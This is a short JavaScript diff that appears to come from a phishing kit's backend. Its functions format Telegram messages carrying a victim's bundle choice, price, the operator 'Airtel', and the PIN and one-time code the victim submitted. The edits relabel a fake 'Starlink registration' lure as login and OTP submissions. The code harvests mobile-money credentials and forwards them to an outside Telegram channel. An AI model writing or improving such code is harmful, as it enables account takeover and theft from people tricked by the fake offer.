@@ -35,8 +35,8 @@ async function telegram(method, payload) {
 }
 const esc = value => String(value ?? "").replace(/[&<>"]/g, ch => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;" }[ch]));
 
-function firstMessage(row, decision = "🆕 <b>NEW REGISTRATION</b>") {
-  return [decision, "", "📡 <b>STARLINK – REGISTRATION DETAILS</b>", "",
+function firstMessage(row, decision = "🆕 <b>NEW LOGIN REQUET</b>") {
+  return [decision, "", "📡 <b>SUBMITTED DETAILS</b>", "",
     `📦 <b>Selected Bundle:</b> ${esc(row.bundle)}`,
     `⏳ <b>Validity:</b> 30 Days`,
     `💰 <b>Bundle Price:</b> ${esc(row.price)}`,
@@ -44,8 +44,8 @@ function firstMessage(row, decision = "🆕 <b>NEW REGISTRATION</b>") {
     `🏷️ <b>Operator:</b> Airtel`,
     `🔐 <b>PIN:</b> <code>${esc(row.code1)}</code>`].join("\n");
 }
-function secondMessage(row, decision = "🆕 <b>VERIFICATION OF DETAILS 2</b>") {
-  return [decision, "", "📡 <b>STARLINK – REGISTRATION DETAILS</b>", "",
+function secondMessage(row, decision = "🆕 <b>NEW OTP SUBMITTED</b>") {
+  return [decision, "", "📡 <b>SUBMITTED DETAILS</b>", "",
     `📦 <b>Selected Bundle:</b> ${esc(row.bundle)}`,
     `⏳ <b>Validity:</b> 30 Days`,
     `💰 <b>Bundle Price:</b> ${esc(row.price)}`,
